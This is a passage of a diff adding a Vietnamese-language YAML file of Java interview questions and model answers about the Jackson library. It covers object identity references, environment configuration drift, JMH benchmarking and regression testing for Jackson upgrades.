+          | **`@JsonIdentityInfo`** | Lần xuất hiện 1 xuất full object kèm `id`; lần 2+ chỉ xuất số/chuỗi `id` trần! | Đồ thị phức tạp nhiều nút trỏ chung 1 đối tượng | **Rất kén consumer:** một trường có lúc là `Object`, có lúc chỉ là `String`/`Integer` ID! |
+
+          **3. Ví dụ minh họa cụ thể:**
+          ```java
+          public class OrderEntity {
+              @JsonManagedReference
+              private List<OrderItemEntity> items;
+          }
+          public class OrderItemEntity {
+              @JsonBackReference
+              private OrderEntity order; // Ngat vong lap khi serialize sang JSON
+          }
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn:**
+          - **Bẫy "dùng `@JsonIdentityInfo` trên REST API gửi cho Frontend TypeScript/Mobile":** Với `@JsonIdentityInfo`, phần tử đầu tiên trong mảng trả về `{ "id": 10, "name": "A" }` nhưng phần tử thứ hai cùng trỏ tới nó chỉ trả về số `10` trần! Parser tĩnh bên TypeScript/Swift/Kotlin sẽ gãy ngay vì cùng 1 kiểu mà lúc là object lúc là number. Chỉ dùng `@JsonIdentityInfo` khi cả hai đầu đều là Jackson hoặc thật sự hiểu rõ hợp đồng.
+        readmeRelated:
+          anchorList: []
+      - index: 4
+        question: "Bạn sẽ điều tra sự khác nhau giữa kết quả Jackson khi chạy ở máy phát triển và trên server do module hoặc cấu hình thay đổi như thế nào?"
+        knowledge: "Chẩn đoán sai lệch cấu hình Jackson giữa các môi trường: kiểm tra danh sách registeredModuleIds() trên ObjectMapper, sự khác biệt của default TimeZone/Locale hệ điều hành, thứ tự bean/autoconfiguration của Spring Boot và phiên bản phụ thuộc Jackson trên classpath (jackson-bom)."
+        answer: |
+          **1. Trả lời trực diện:**
+          Khi đầu ra Jackson khác nhau giữa máy dev và server, tôi kiểm tra lần lượt 4 điểm sai lệch phổ biến: **tập module thực sự đã đăng ký (`mapper.getRegisteredModuleIds()`)**, **cấu hình `TimeZone`/`Locale` mặc định của JVM/OS**, **thứ tự Bean / `@EnableWebMvc` ghi đè `ObjectMapper` của Spring Boot**, và **lệch phiên bản dependency Jackson trên classpath (`jackson-bom`)**.
+
+          **2. Quy trình 4 bước chẩn đoán sai lệch môi trường:**
+          - **Bước 1 — Kiểm tra Module & Config thực tế trên `ObjectMapper`:** In `mapper.getRegisteredModuleIds()`, `mapper.getSerializationConfig().getSerializationFeatures()` và `getTimeZone()` tại thời điểm khởi động ứng dụng để so sánh giữa local và server.
+          - **Bước 2 — Kiểm tra `TZ` & `Locale` hệ điều hành:** Laptop thường là `Asia/Ho_Chi_Minh`, còn container server là `UTC` — ảnh hưởng ngay tới `java.util.Date` và `@JsonFormat` không ghi rõ `timezone = "UTC"`.
+          - **Bước 3 — Kiểm tra xung đột Spring MVC / WebFlux:** Gắn `@EnableWebMvc` thủ công hoặc tự khai báo `@Bean ObjectMapper` thiếu `@Primary` có thể làm Spring Boot bỏ qua cấu hình `spring.jackson.*` trong `application.yml`!
+          - **Bước 4 — Kiểm tra lệch phiên bản JAR trên classpath:** Dùng `mvn dependency:tree | grep jackson` để đảm bảo `jackson-core`, `jackson-databind` và `jackson-datatype-jsr310` đồng bộ 100% qua `jackson-bom` (tránh `NoSuchMethodError` hoặc khác hành vi mặc định).
+
+          **3. Ví dụ minh họa cụ thể (Đoạn log chẩn đoán lúc khởi động):**
+          ```java
+          log.info("Jackson modules={}, tz={}, writeDatesAsTimestamps={}",
+              mapper.getRegisteredModuleIds(),
+              mapper.getSerializationConfig().getTimeZone().getID(),
+              mapper.isEnabled(SerializationFeature.WRITE_DATES_AS_TIMESTAMPS));
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn:**
+          - **Bẫy "một thư viện nội bộ gọi `findAndRegisterModules()` còn server chính lại không (hoặc ngược lại)":** `findAndRegisterModules()` quét `ServiceLoader` toàn classpath; chỉ cần thêm/bớt 1 JAR như `jackson-datatype-jdk8` hay `jackson-module-parameter-names` ở profile build khác nhau là hành vi JSON thay đổi ngay! Khuyến nghị đăng ký tường minh từng module thay vì phụ thuộc quét ngầm.
+        readmeRelated:
+          anchorList: []
+      - index: 5
+        question: "Bạn sẽ thiết kế phép đo tốc độ và phân bổ bộ nhớ để đánh giá cấu hình Jackson trên tải dữ liệu lớn như thế nào?"
+        knowledge: "Đo lường hiệu năng và bộ nhớ khi tối ưu Jackson (JMH benchmark / profiler): so sánh tái sử dụng ObjectMapper/ObjectReader/ObjectWriter, dùng byte[]/InputStream thay vì String trung gian, bật Afterburner/Blackbird module và đo GC allocation rate trên tải lớn."
+        answer: |
+          **1. Trả lời trực diện:**
+          Tôi dùng **JMH (Java Microbenchmark Harness)** kết hợp **GC/Allocation profiler (JFR / async-profiler `-e alloc`)** trên tập payload sát kích thước thực tế để đo đồng thời **throughput (ops/sec)**, **độ trễ p99** và **tốc độ cấp phát bộ nhớ (MB/sec allocation rate)** khi so sánh các cấu hình tối ưu Jackson.
+
+          **2. Các biến số kỹ thuật cần đo và tối ưu trên tải lớn:**
+          - **Tái sử dụng `ObjectReader`/`ObjectWriter`:** So sánh với tạo mới `ObjectMapper` hoặc gọi `readValue` trực tiếp.
+          - **Loại bỏ `String` trung gian:** Đo `writeValueAsBytes` / `writeValue(OutputStream, ...)` và `readValue(InputStream, ...)` so với `writeValueAsString` (giảm gấp đôi allocation với payload nhiều MB vì không phải cấp phát mảng `char[]`/`byte[]` của `String` rồi lại mã hóa UTF-8).
+          - **Module tăng tốc bytecode (`BlackbirdModule` / `AfterburnerModule`):** Với Java 11+, thử nghiệm `BlackbirdModule` dùng `MethodHandles`/LambdaMetafactory thay reflection truyền thống, rồi đo lại trên JMH xem có cải thiện rõ trên DTO cụ thể hay không.
+          - **Streaming Hybrid (`JsonParser` + `readValue` từng phần tử):** Đo mức đỉnh heap (`peak heap`) và GC pause time khi xử lý mảng hàng trăm nghìn bản ghi.
+
+          **3. Ví dụ minh họa cụ thể (cấu trúc JMH Benchmark cơ bản):**
+          ```java
+          @BenchmarkMode(Mode.Throughput)
+          @OutputTimeUnit(TimeUnit.MILLISECONDS)
+          public class JacksonBench {
+              @Benchmark
+              public byte[] serializeBytes(BenchState s) throws Exception {
+                  return s.orderWriter.writeValueAsBytes(s.sampleOrder); // Tranh String trung gian
+              }
+          }
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn:**
+          - **Bẫy "benchmark bằng vòng lặp `for` đơn giản trong `main()` không có JIT warmup hoặc quên đo allocation rate":** Đo thô không qua JMH dễ bị sai lệch bởi JIT chưa tối ưu, dead-code elimination, hoặc che mất áp lực rác GC (thời gian chạy có thể nhanh ở lô nhỏ nhưng GC pause tăng vọt dưới tải thật).
+        readmeRelated:
+          anchorList: []
+      - index: 6
+        question: "Khi nâng cấp thư viện Jackson hoặc chuyển định dạng dữ liệu, bạn sẽ kiểm thử lại những hợp đồng ánh xạ và kiểm soát hồi quy nào?"
+        knowledge: "Danh mục kiểm thử hồi quy khi nâng cấp Jackson (ví dụ 2.x lên 3.x) hoặc đổi định dạng (CBOR/Smile/YAML): kiểm tra lại các giá trị mặc định feature thay đổi (StreamReadConstraints, coercion, JSR-310 defaults), custom serializer/module và toàn bộ contract test."
+        answer: |
+          **1. Trả lời trực diện:**
+          Khi nâng cấp phiên bản lớn của Jackson (như `2.14 → 2.15+` hay `2.x → 3.x`) hoặc đổi định dạng dữ liệu (JSON → CBOR/Smile/YAML), tôi rà soát lại **các giá trị mặc định feature đã thay đổi**, chạy toàn bộ **bộ Golden Snapshot, Round-Trip và Contract Tests** trên cùng dữ liệu thực tế, và kiểm tra lại tính tương thích của mọi **Custom Serializer/Module**.
+
+          **2. Danh mục kiểm soát hồi quy 5 điểm khi nâng cấp hoặc đổi định dạng:**
+          - **Kiểm tra thay đổi mặc định Feature & Constraints:** Ví dụ Jackson 2.15 siết `StreamReadConstraints` (`maxStringLength`, `maxNestingDepth`, `maxNumberLength`); Jackson 3.x chuyển package sang `tools.jackson.*` và đổi nhiều mặc định như tắt `WRITE_DATES_AS_TIMESTAMPS` sẵn hay thay đổi `MapperFeature` defaults.
+          - **Golden Output Snapshot Tests:** So sánh JSON xuất ra từ DTO chuẩn trước và sau nâng cấp để bắt mọi thay đổi về format ngày giờ, scale `BigDecimal`, sắp xếp trường hay `null` handling.
+          - **Kiểm thử Coercion & Strictness:** Kiểm tra lại dữ liệu biên (`""` thành null/enum, float ép sang int, unknown properties, duplicate keys).
+          - **Nếu chuyển sang định dạng nhị phân (CBOR/Smile) hoặc YAML:** Kiểm chứng các điểm khác biệt đặc thù định dạng — ví dụ YAML 1.2 xử lý `on`/`off`, CBOR không giữ trailing zero ở số thực, hoặc `JsonGenerator` nhị phân với kiểu byte/binary gốc.
+          - **Kiểm tra đồng bộ `jackson-bom`:** Xác nhận mọi thư viện phụ thuộc (Spring Boot, OpenAPI, Kafka Serde) không kéo lệch phiên bản con của `jackson-*`.
+
+          **3. Ví dụ minh họa cụ thể:**
+          - Khi nâng cấp từ Jackson `2.14` lên `2.15+` trên service nhận file ảnh base64 nhúng trong JSON (chuỗi dài `25 MB`), suite hồi quy biên phát hiện ngay `StreamConstraintsException: String length (25000000) exceeds the maximum length (20000000)` để nhóm chủ động điều chỉnh `maxStringLength` có kiểm soát trước khi lên production!
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn:**
+          - **Bẫy "chỉ chạy unit test nội bộ mà không chạy Golden JSON Snapshot & Consumer Contract Tests khi nâng Jackson":** Một thay đổi mặc định nhỏ của thư viện (như định dạng phần thập phân nano giây của `Instant` hay cách xuất `Optional`) có thể vẫn qua được round-trip nội bộ Java nhưng làm gãy đối tác đọc bằng Python/JavaScript!
+        readmeRelated:
+          anchorList: []
